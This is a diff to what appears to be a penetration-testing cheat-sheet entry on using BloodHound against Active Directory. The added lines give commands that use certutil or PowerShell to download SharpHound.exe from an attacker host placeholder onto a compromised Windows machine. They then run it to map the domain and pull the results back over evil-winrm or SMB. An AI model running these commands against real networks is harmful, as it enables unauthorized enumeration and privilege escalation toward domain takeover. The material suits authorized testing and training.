@@ -667,8 +667,21 @@ lookupsid.py <domain>/<ip> -no-pass | head`,
     id: "ad-bh",
     section: "Active Directory",
     title: "Reading BloodHound",
-    look: "Shortest path from your owned user to Domain Admins or to a computer you can admin. You are not collecting the domain to admire it. A finding is a path of one to three edges you recognise. No path, and a second collection, is noise. The graph will not change. Local privesc on a domain-joined host is the missing edge. Do the first edge only. Do not pre-plan six hops.",
-    cmd: `bloodhound-python -u <user> -p '<pass>' -d <domain> -ns <dc> -c All --zip
+    look: "Shortest path from your owned user to Domain Admins or to a computer you can admin. You are not collecting the domain to admire it. On a domain-joined Windows foothold, collect with SharpHound.exe. From Kali with creds only, use bloodhound-python. A finding is a path of one to three edges you recognise. No path, and a second collection, is noise. The graph will not change. Local privesc on a domain-joined host is the missing edge. Do the first edge only. Do not pre-plan six hops.",
+    cmd: `# Windows foothold, domain-joined. Preferred. Pull from the desk file host.
+certutil -urlcache -split -f http://<KALI>/SharpHound.exe C:\\Windows\\Temp\\SharpHound.exe
+# or, if certutil is blocked
+powershell -c "iwr http://<KALI>/SharpHound.exe -OutFile C:\\Windows\\Temp\\SharpHound.exe"
+# current writable folder is fine if Temp is not
+cd C:\\Windows\\Temp
+.\\SharpHound.exe -c All,GPOLocalGroup --zipfilename bh.zip
+# if the collector cannot see the domain or the DC
+# .\\SharpHound.exe -c All,GPOLocalGroup --zipfilename bh.zip -d <domain> --domaincontroller <dc>
+# pull bh.zip to Kali: evil-winrm download bh.zip, or an SMB share
+
+# Kali only, creds, no Windows shell yet
+bloodhound-python -u <user> -p '<pass>' -d <domain> -ns <dc> -c All --zip
+
 # import once
 # queries:
 # shortest path to Domain Admins from owned
